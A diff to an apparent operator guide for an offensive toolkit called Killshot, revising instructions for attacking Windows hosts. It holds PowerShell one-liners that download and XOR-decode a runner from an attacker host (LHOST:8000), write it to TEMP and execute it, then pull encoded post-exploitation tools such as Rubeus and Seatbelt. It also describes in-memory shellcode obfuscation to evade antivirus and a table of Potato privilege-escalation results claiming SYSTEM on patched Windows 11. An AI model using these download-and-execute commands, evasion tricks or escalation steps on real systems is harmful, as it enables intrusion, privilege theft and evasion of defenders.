@@ -141,7 +141,7 @@ print(r.std_out.decode(errors='replace'))
 
 ```powershell
 # One-liner: download + decode + run remote enc (no files on disk except r.exe):
-$h=New-Object -ComObject WinHttp.WinHttpRequest.5.1;$h.Open('GET','http://LHOST:8000/runner_c.dat',$false);$h.Send();$d=$h.ResponseBody;$o=New-Object byte[] $d.Length;for($i=0;$i -lt $d.Length;$i++){$o[$i]=$d[$i] -bxor 0x5A};[System.IO.File]::WriteAllBytes("$env:TEMP\r.exe",$o);& "$env:TEMP\r.exe" -remote http://LHOST:8000/sharpup.enc -sha256 <ENC_SHA256>
+$h=New-Object -ComObject WinHttp.WinHttpRequest.5.1;$h.Open('GET','http://LHOST:8000/runner_c.dat',$false);$h.Send();$d=$h.ResponseBody;$o=New-Object byte[] $d.Length;for($i=0;$i -lt $d.Length;$i++){$o[$i]=$d[$i] -bxor 0x5A};[System.IO.File]::WriteAllBytes("$env:TEMP\r.exe",$o);& "$env:TEMP\r.exe" -remote http://LHOST:8000/sharpup.enc
 ```
 
 Or split steps if you prefer:
@@ -149,13 +149,13 @@ Or split steps if you prefer:
 # Step 1 — download and decode runner:
 $h=New-Object -ComObject WinHttp.WinHttpRequest.5.1;$h.Open('GET','http://LHOST:8000/runner_c.dat',$false);$h.Send();$d=$h.ResponseBody;$o=New-Object byte[] $d.Length;for($i=0;$i -lt $d.Length;$i++){$o[$i]=$d[$i] -bxor 0x5A};[System.IO.File]::WriteAllBytes("$env:TEMP\r.exe",$o)
 
-# Step 2 — run any tool with its encoded-artifact SHA-256:
-& "$env:TEMP\r.exe" -remote http://LHOST:8000/sharpup.enc -sha256 <ENC_SHA256>
-& "$env:TEMP\r.exe" -remote http://LHOST:8000/rubeus.enc -sha256 <ENC_SHA256>
-& "$env:TEMP\r.exe" -remote http://LHOST:8000/seatbelt.enc -sha256 <ENC_SHA256>
+# Step 2 — run any tool via remote .enc (output goes directly to terminal):
+& "$env:TEMP\r.exe" -remote http://LHOST:8000/sharpup.enc
+& "$env:TEMP\r.exe" -remote http://LHOST:8000/rubeus.enc
+& "$env:TEMP\r.exe" -remote http://LHOST:8000/seatbelt.enc
 ```
 
-> **Runner output flow:** `r.exe` output goes directly to the calling process's stdout. In WinRM, evil-winrm, and NetExec, output appears in-line in the terminal. No named pipe, no temp files needed.
+> **Runner output flow:** `r.exe` output goes directly to the calling process's stdout. In WinRM/evil-winrm/nxc, output appears in-line in the terminal. No named pipe, no temp files needed.
 
 > **Note:** The runner does a 2–5 second XOR-sleep before executing the shellcode. This is expected — it obfuscates the shellcode in memory during the AV scan window. Output appears after the sleep.
 
@@ -785,9 +785,9 @@ When you have `SeImpersonatePrivilege` (IIS, MSSQL service, any service account)
 | JuicyPotatoNG | DCOM CLSID | ❌ All CLSIDs blocked |
 | BadPotato | Named pipe + Print Spooler | ❌ Spooler disabled |
 | EfsPotato | EFS RPC trigger | ❌ EfsRpcEncryptFileSrv call rejected |
-| SweetPotato | EFS RPC + child-synchronized process launch | PASS — SYSTEM and command output confirmed through Killshot's runner |
+| SweetPotato | Multi-method (PrintSpoofer path) | ❌ PrintSpoofer path failed |
 
-**GodPotato and Killshot's synchronized SweetPotato build have both produced SYSTEM on fully-patched Windows 11 24H2. Other variants remain environment-dependent.**
+**GodPotato is the only reliable option on fully-patched Windows 11 24H2.**
 
 ```bash
 # Most useful GodPotato commands:
